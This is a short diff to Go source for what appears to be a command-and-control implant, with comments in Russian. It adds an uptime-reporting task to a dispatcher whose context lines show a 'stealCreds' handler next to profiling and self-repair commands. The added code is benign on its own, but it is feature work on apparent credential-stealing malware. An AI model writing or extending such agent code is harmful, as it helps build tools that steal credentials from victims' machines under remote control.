@@ -36,6 +36,8 @@ const (
 // Version — версия агента, заполняется при сборке (-ldflags).
 var Version = "0.1.0-dev"
 
+var startTime = time.Now()
+
 type Config struct {
 	ServerURL string   `json:"server_url"`
 	Secret    string   `json:"secret"`
@@ -447,6 +449,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "uptime":
+		payload, herr = agentUptime()
 	case "autofix":
 		payload, herr = a.autofix(arg)
 	case "selftest":
@@ -578,6 +582,13 @@ func packsTemp(cmd string) bool {
 func lowDisk() bool {
 	mb, err := freeTempMB()
 	return err == nil && mb < 150
+}
+
+// agentUptime — сколько живёт процесс и машина.
+func agentUptime() (map[string]any, error) {
+	up, _ := uptimeDump()
+	up["agent_sec"] = int(time.Since(startTime).Seconds())
+	return up, nil
 }
 
 // autofix — вкл/выкл самопочинку (off|on), состояние в конфиге.
